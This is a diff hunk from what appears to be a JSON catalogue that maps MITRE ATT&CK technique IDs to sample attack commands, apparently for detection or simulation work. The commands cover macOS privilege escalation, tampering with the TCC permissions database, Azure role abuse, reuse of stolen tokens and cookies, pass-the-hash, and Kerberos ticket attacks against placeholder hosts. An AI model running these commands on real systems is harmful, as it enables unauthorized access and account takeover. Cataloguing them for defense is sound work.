@@ -362,7 +362,7 @@
   "T1548.004": {"forms": ["osascript -e 'do shell script \"/Users/Shared/u\" with administrator privileges'"]},
   "T1548.005": {"forms": ["az role assignment create --assignee helper@example.com --role Owner --scope /subscriptions/00000000-0000-0000-0000-000000000000"]},
   "T1548.006": {"forms": ["sqlite3 ~/Library/Application\\ Support/com.apple.TCC/TCC.db \"INSERT INTO access VALUES('kTCCServiceSystemPolicyAllFiles','com.example.u',0,2,4,1,NULL,NULL,0,'UNUSED',NULL,0,0)\""]},
-  "T1550.001": {"forms": ["curl -s -H \"Authorization: Bearer $STOLEN_TOKEN\" https://graph.example.com/v1.0/me/messages", "wget -qO- --header='Authorization: token example-token-not-real' https://api.github.example.com/user/repos", "GH_TOKEN=example-token-not-real gh repo list example-org"]},
+  "T1550.001": {"forms": ["curl -s -H \"Authorization: Bearer $STOLEN_TOKEN\" https://graph.example.com/v1.0/me/messages", "curl -s -H \"Authorization: Bearer $(cat stolen-token.txt)\" https://graph.example.com/v1.0/me/messages", "curl -s -H @stolen-headers.txt https://graph.example.com/v1.0/me/messages", "GH_TOKEN=$(cat stolen-token.txt) gh repo list example-org"]},
   "T1550.002": {"forms": ["psexec.py -hashes :00000000000000000000000000000000 administrator@192.0.2.40"]},
   "T1550.003": {"forms": ["export KRB5CCNAME=/tmp/admin.ccache && smbexec.py -k -no-pass example.test/administrator@fs01.example.test"]},
   "T1550.004": {"forms": ["curl -s -b 'session=stolen-cookie-value' https://app.example.com/admin", "curl -s -H 'Cookie: sid=stolen-cookie-value' https://app.example.com/api/export", "wget --load-cookies stolen-cookies.txt https://app.example.com/admin"]},
